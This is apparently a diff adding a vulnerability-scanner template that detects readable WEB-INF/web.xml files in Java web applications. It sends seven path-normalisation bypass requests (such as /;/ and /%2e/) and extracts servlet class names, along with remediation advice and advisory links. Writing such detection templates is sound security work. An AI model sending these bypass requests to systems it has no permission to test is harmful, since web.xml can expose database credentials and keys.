@@ -1,0 +1,81 @@
+id: web-inf-web-xml-disclosure
+
+info:
+  name: Java Web Application WEB-INF/web.xml - Disclosure
+  author: pdneo
+  severity: medium
+  description: |
+    The deployment descriptor WEB-INF/web.xml of a Java web application is readable. Servlet containers must never serve /WEB-INF, but it leaks when a plain web server (nginx, Apache httpd) serves an exploded WAR, or through path-normalisation variants that some containers and front ends resolve differently: /;/ (Resin 4.0.52-4.0.56, Jira, Confluence, VMware Workspace ONE Access), /%2e/ (Jetty 9.4.37-9.4.38), /%u002e/ and /.%00/ (Jetty up to 9.4.42), /WEB-INF./ and /web-inf/ (case-insensitive or Windows file systems, e.g. WildFly before 10).
+  impact: |
+    web.xml maps every servlet, filter, listener and security constraint of the application and often holds init parameters with JDBC URLs, credentials or keys. A readable WEB-INF usually also exposes WEB-INF/classes (configuration files, compiled code) and WEB-INF/lib.
+  remediation: |
+    Never serve an exploded WAR directory with a plain web server; deny /WEB-INF and /META-INF (case-insensitively, after normalisation) at the front end, and update the servlet container to a version that rejects these path variants.
+  reference:
+    - https://jakarta.ee/specifications/servlet/6.0/jakarta-servlet-spec-6.0#web-application-archive-file
+    - https://github.com/eclipse/jetty.project/security/advisories/GHSA-v7ff-8wcx-gmc5
+    - https://github.com/eclipse/jetty.project/security/advisories/GHSA-vjv5-gp2w-65vm
+    - https://www.invicti.com/web-application-vulnerabilities/web-inf-web-xml-disclosure
+  metadata:
+    max-request: 7
+    vendor: generic
+    product: java-servlet
+  tags: misconfig,exposure,java,j2ee,web-inf,config
+
+http:
+  - raw:
+      - |+
+        GET /WEB-INF/web.xml HTTP/1.1
+        Host: {{Hostname}}
+
+      - |+
+        GET /;/WEB-INF/web.xml HTTP/1.1
+        Host: {{Hostname}}
+
+      - |+
+        GET /%2e/WEB-INF/web.xml HTTP/1.1
+        Host: {{Hostname}}
+
+      - |+
+        GET /%u002e/WEB-INF/web.xml HTTP/1.1
+        Host: {{Hostname}}
+
+      - |+
+        GET /.%00/WEB-INF/web.xml HTTP/1.1
+        Host: {{Hostname}}
+
+      - |+
+        GET /WEB-INF./web.xml HTTP/1.1
+        Host: {{Hostname}}
+
+      - |+
+        GET /web-inf/web.xml HTTP/1.1
+        Host: {{Hostname}}
+
+    unsafe: true
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "<web-app"
+          - "</web-app>"
+        condition: and
+
+      - type: regex
+        part: body
+        regex:
+          - '<(servlet|servlet-mapping|filter|filter-mapping|listener|context-param|welcome-file-list|security-constraint)>'
+
+      - type: status
+        status:
+          - 200
+
+    extractors:
+      - type: regex
+        name: servlet_class
+        part: body
+        group: 1
+        regex:
+          - '<(?:servlet|filter|listener)-class>\s*([A-Za-z0-9_.$]+)\s*</(?:servlet|filter|listener)-class>'
